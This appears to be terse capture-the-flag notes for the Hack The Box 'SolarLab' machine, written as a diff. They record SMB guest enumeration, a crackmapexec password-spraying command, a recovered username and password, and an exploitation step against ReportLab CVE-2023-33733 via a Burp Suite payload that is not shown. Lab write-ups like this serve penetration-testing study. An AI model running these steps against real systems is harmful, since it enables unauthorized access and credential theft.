@@ -1,0 +1,10 @@
+solarlab.htb, 80
+report.solarlab.htb, 6791
+$ smbclient //solarlab.htb/Documents -U Guest
+--> details-file.xlsx
+$ crackmapexec smb -u blake -p pwdfile
+blakeb:ThisCanB3typedeasily1@
+--> report.solarlab.htb, 6791 | Reportlabs, CVE-2023-33733
+Training Request
+--> payload.txt
+Insert Code via Burp Suite
